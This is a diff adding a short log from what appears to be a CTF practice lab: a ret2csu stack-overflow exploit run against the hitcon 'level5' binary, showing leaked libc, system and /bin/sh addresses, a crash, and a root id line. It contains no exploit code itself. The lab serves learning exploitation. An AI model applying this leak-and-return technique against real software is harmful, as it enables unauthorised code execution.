@@ -1,0 +1,13 @@
+[x] Starting local process '/home/momoi/lab2a/challenges/pwn/linux/user-mode/stackoverflow/ret2__libc_csu_init/hitcon-level5/./level5'
+[+] Starting local process '/home/momoi/lab2a/challenges/pwn/linux/user-mode/stackoverflow/ret2__libc_csu_init/hitcon-level5/./level5': pid 1022
+[+] write@libc = 0x7ffff7d14940
+[+] libc_base = 0x7ffff7c00000, system = 0x7ffff7c50d00, binsh = 0x7ffff7dd8678
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 21B
+[x] Receiving all data: 60B
+[+] Receiving all data: Done (60B)
+[*] Process '/home/momoi/lab2a/challenges/pwn/linux/user-mode/stackoverflow/ret2__libc_csu_init/hitcon-level5/./level5' stopped with exit code -11 (SIGSEGV) (pid 1022)
+[+] PWNED by ret2csu
+uid=0(root) gid=0(root) groups=0(root)
+
